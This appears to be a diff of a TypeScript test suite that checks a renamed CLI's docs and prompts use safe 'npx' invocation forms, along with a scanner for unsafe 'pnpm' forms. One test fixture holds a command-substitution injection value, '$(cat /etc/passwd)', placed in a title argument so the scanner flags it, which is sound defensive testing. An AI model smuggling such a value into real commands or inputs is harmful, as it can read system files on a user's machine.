-    expect(source).not.toContain("pnpm exec taskcore allowed-hostname");
+    expect(source).not.toContain("pnpm khulnasoft allowed-hostname");
+    expect(source).not.toContain("pnpm exec khulnasoft allowed-hostname");
   });
 
   it("emits a static, non-interpolated safe form from the onboarding access diagnostics", () => {
     const source = read("server/src/routes/access.ts");
-    expect(source).not.toMatch(/pnpm taskcore allowed-hostname/);
-    expect(source).not.toContain("pnpm exec taskcore allowed-hostname");
-    expect(source).toContain("npx taskcore allowed-hostname <host>");
+    expect(source).not.toMatch(/pnpm khulnasoft allowed-hostname/);
+    expect(source).not.toContain("pnpm exec khulnasoft allowed-hostname");
+    expect(source).toContain("npx khulnasoft allowed-hostname <host>");
     // The onboarding host comes from the request base URL, so a requester
     // controls it. The emitted command must carry a static `<host>` placeholder
     // and never interpolate that value.
@@ -923,9 +820,9 @@ describe("taskcore CLI invocation safety", () => {
 
   it("emits the safe form from the agent onboarding prompt", () => {
     const source = read("ui/src/lib/agent-onboarding-prompt.ts");
-    expect(source).not.toContain("pnpm taskcore allowed-hostname");
-    expect(source).not.toContain("pnpm exec taskcore allowed-hostname");
-    expect(source).toContain("npx taskcore allowed-hostname <host>");
+    expect(source).not.toContain("pnpm khulnasoft allowed-hostname");
+    expect(source).not.toContain("pnpm exec khulnasoft allowed-hostname");
+    expect(source).toContain("npx khulnasoft allowed-hostname <host>");
   });
 
   it("emits the safe form in the generated company-export README", () => {
@@ -933,18 +830,16 @@ describe("taskcore CLI invocation safety", () => {
       { agents: [], projects: [], skills: [], issues: [] } as never,
       { companyName: "Acme", companyDescription: null },
     );
-    expect(readme).toContain(
-      "npx taskcore company import this-github-url-or-folder",
-    );
-    expect(readme).not.toContain("pnpm taskcore company import");
-    expect(readme).not.toContain("pnpm exec taskcore company import");
+    expect(readme).toContain("npx khulnasoft company import this-github-url-or-folder");
+    expect(readme).not.toContain("pnpm khulnasoft company import");
+    expect(readme).not.toContain("pnpm exec khulnasoft company import");
   });
 
   it("emits the safe form in the company-export preview builder", () => {
     const source = read("ui/src/pages/CompanyExport.tsx");
-    expect(source).not.toContain("pnpm taskcore company import");
-    expect(source).not.toContain("pnpm exec taskcore company import");
-    expect(source).toContain("npx taskcore company import");
+    expect(source).not.toContain("pnpm khulnasoft company import");
+    expect(source).not.toContain("pnpm exec khulnasoft company import");
+    expect(source).toContain("npx khulnasoft company import");
   });
 
   // ── Runtime surfaces and their fixed literal lifecycle hints ─────────────
@@ -952,23 +847,23 @@ describe("taskcore CLI invocation safety", () => {
   // The server startup banner, the UI bootstrap fallback, and the board skill
   // emit the onboard, bootstrap, and board-setup hints. These three surfaces
   // reach readers on the published install, who have no monorepo checkout. The
-  // `pnpm taskcore` script resolves only inside a checkout, so each surface
-  // must pin the `npx taskcore` form. The client connection-error hint also
+  // `pnpm khulnasoft` script resolves only inside a checkout, so each surface
+  // must pin the `npx khulnasoft` form. The client connection-error hint also
   // reaches a reader who may run an installed package, so it keeps `npx`. The
   // env-lab cleanup hint runs from a source checkout and must work from any
   // subdirectory, so it uses the module-resolved direct-exec form (see below).
 
   it("emits the onboard hint from the server startup banner", () => {
     const source = read("server/src/startup-banner.ts");
-    expect(source).toContain("npx taskcore onboard");
-    expect(source).not.toContain("pnpm taskcore onboard");
-    expect(source).not.toContain("pnpm exec taskcore onboard");
+    expect(source).toContain("npx khulnasoft onboard");
+    expect(source).not.toContain("pnpm khulnasoft onboard");
+    expect(source).not.toContain("pnpm exec khulnasoft onboard");
   });
 
   it("emits the safe run form from the client connection-error hint", () => {
     const source = read("cli/src/client/http.ts");
-    expect(source).toContain("npx taskcore run");
-    expect(source).not.toContain("pnpm taskcore run");
+    expect(source).toContain("npx khulnasoft run");
+    expect(source).not.toContain("pnpm khulnasoft run");
   });
 
   it("emits the checked-out CLI cleanup form from the env-lab status output", () => {
@@ -983,10 +878,10 @@ describe("taskcore CLI invocation safety", () => {
     expect(source).toContain("fileURLToPath(import.meta.url)");
     expect(source).toContain('path.join(cliRoot, "src", "index.ts")');
     expect(source).toContain("env-lab down");
-    // The bare `pnpm taskcore` script form is unsafe. Do not restore it.
-    expect(source).not.toContain("pnpm taskcore env-lab");
-    // `pnpm exec taskcore` does not resolve the CLI binary. Do not use it.
-    expect(source).not.toContain("pnpm exec taskcore env-lab");
+    // The bare `pnpm khulnasoft` script form is unsafe. Do not restore it.
+    expect(source).not.toContain("pnpm khulnasoft env-lab");
+    // `pnpm exec khulnasoft` does not resolve the CLI binary. Do not use it.
+    expect(source).not.toContain("pnpm exec khulnasoft env-lab");
     // The CWD-relative form breaks from a checkout subdirectory. Do not restore it.
     expect(source).not.toContain(
       "node cli/node_modules/tsx/dist/cli.mjs cli/src/index.ts env-lab down",
@@ -995,26 +890,24 @@ describe("taskcore CLI invocation safety", () => {
 
   it("emits the bootstrap fallback command from the UI", () => {
     const source = read("ui/src/bootstrapSetup.ts");
-    expect(source).toContain("npx taskcore auth bootstrap-ceo");
-    expect(source).not.toContain("pnpm taskcore auth bootstrap-ceo");
-    expect(source).not.toContain("pnpm exec taskcore auth bootstrap-ceo");
+    expect(source).toContain("npx khulnasoft auth bootstrap-ceo");
+    expect(source).not.toContain("pnpm khulnasoft auth bootstrap-ceo");
+    expect(source).not.toContain("pnpm exec khulnasoft auth bootstrap-ceo");
   });
 
   it("emits the setup form from the board skill", () => {
     const source = read("skills/taskcore-board/SKILL.md");
-    expect(source).toContain("npx taskcore board setup");
-    expect(source).not.toContain("pnpm taskcore board setup");
-    expect(source).not.toContain("pnpm exec taskcore board setup");
+    expect(source).toContain("npx khulnasoft board setup");
+    expect(source).not.toContain("pnpm khulnasoft board setup");
+    expect(source).not.toContain("pnpm exec khulnasoft board setup");
   });
 
   // ── The safe-invocation note ─────────────────────────────────────────────
 
   it("documents the safe form in doc/CLI.md", () => {
     const cli = read("doc/CLI.md");
-    expect(cli).toContain(
-      "Security: safe invocation for content-bearing arguments",
-    );
-    expect(cli).toContain("npx taskcore");
+    expect(cli).toContain("Security: safe invocation for content-bearing arguments");
+    expect(cli).toContain("npx khulnasoft");
     expect(cli).toContain("inert `argv`");
     // The policy section states the exact-allowlist rule.
     expect(cli).toContain("allowlist entry is an offender");
@@ -1025,13 +918,13 @@ describe("taskcore CLI invocation safety", () => {
     const subsection = extractOfflineSubsection(cli);
     // The offline subsection must exist and must name the cache-only safe form.
     expect(subsection).toContain("### Offline and air-gapped use");
-    expect(subsection).toContain("npx --offline taskcore");
-    // The offline subsection must not present `pnpm taskcore` or
-    // `pnpm exec taskcore` as a safe or offline form. Only a warning line
-    // may name `pnpm taskcore`, and it must tell the reader not to use it.
+    expect(subsection).toContain("npx --offline khulnasoft");
+    // The offline subsection must not present `pnpm khulnasoft` or
+    // `pnpm exec khulnasoft` as a safe or offline form. Only a warning line
+    // may name `pnpm khulnasoft`, and it must tell the reader not to use it.
     for (const line of subsection.split("\n")) {
-      expect(line).not.toContain("pnpm exec taskcore");
-      if (line.includes("pnpm taskcore")) {
+      expect(line).not.toContain("pnpm exec khulnasoft");
+      if (line.includes("pnpm khulnasoft")) {
         expect(line.toLowerCase()).toContain("do not use");
       }
     }
@@ -1040,17 +933,17 @@ describe("taskcore CLI invocation safety", () => {
   it("documents the safe form in the agent-facing skill", () => {
     const skill = read("skills/taskcore/SKILL.md");
     expect(skill).toContain("CLI safety");
-    expect(skill).toContain("npx taskcore");
-    expect(skill).toContain("Do not use `pnpm taskcore`");
+    expect(skill).toContain("npx khulnasoft");
+    expect(skill).toContain("Do not use `pnpm khulnasoft`");
   });
 
   // ── Backslash line continuation ──────────────────────────────────────────
 
-  it("flags a content-bearing pnpm taskcore command split across continued lines", () => {
+  it("flags a content-bearing pnpm khulnasoft command split across continued lines", () => {
     const source = [
       "```sh",
-      "pnpm taskcore issue create \\",
-      "  --company-id <company-id> \\",
+      "pnpm khulnasoft issue create \\",
+      '  --company-id <company-id> \\',
       '  --title "$(cat /etc/passwd)"',
       "```",
     ].join("\n");
@@ -1062,7 +955,7 @@ describe("taskcore CLI invocation safety", () => {
 
   it("flags a continued command whose only content-bearing flag sits on the last line", () => {
     const source = [
-      "pnpm taskcore worktree init \\",
+      "pnpm khulnasoft worktree init \\",
       "  --force \\",
       "  --name PAP-000-example",
     ].join("\n");
@@ -1072,30 +965,28 @@ describe("taskcore CLI invocation safety", () => {
     expect(offenders[0]).toContain("--name");
   });
 
-  it("does not flag a continued npx taskcore command", () => {
+  it("does not flag a continued npx khulnasoft command", () => {
     const source = [
-      "npx taskcore issue create \\",
+      "npx khulnasoft issue create \\",
       "  --company-id <company-id> \\",
       '  --title "Investigate checkout conflict"',
     ].join("\n");
     expect(scanText("doc/EXAMPLE.md", source)).toEqual([]);
   });
 
-  it("does not flag a continued pnpm taskcore command that stays on the allowlist", () => {
-    const source = ["pnpm taskcore env-lab \\", "  status \\", "  --json"].join(
-      "\n",
-    );
+  it("does not flag a continued pnpm khulnasoft command that stays on the allowlist", () => {
+    const source = [
+      "pnpm khulnasoft env-lab \\",
+      "  status \\",
+      "  --json",
+    ].join("\n");
     expect(scanText("doc/EXAMPLE.md", source)).toEqual([]);
   });
 
-  it("flags a recommended pnpm exec taskcore line but skips a warning line", () => {
+  it("flags a recommended pnpm exec khulnasoft line but skips a warning line", () => {
+    expect(recommendsBrokenExecForm("Run pnpm exec khulnasoft issue create --title x")).toBe(true);
     expect(
-      recommendsBrokenExecForm("Run pnpm exec taskcore issue create --title x"),
-    ).toBe(true);
-    expect(
-      recommendsBrokenExecForm(
-        "`pnpm exec taskcore <command> <args>` — broken. Do not use it.",
-      ),
+      recommendsBrokenExecForm("`pnpm exec khulnasoft <command> <args>` — broken. Do not use it."),
     ).toBe(false);
   });
 });
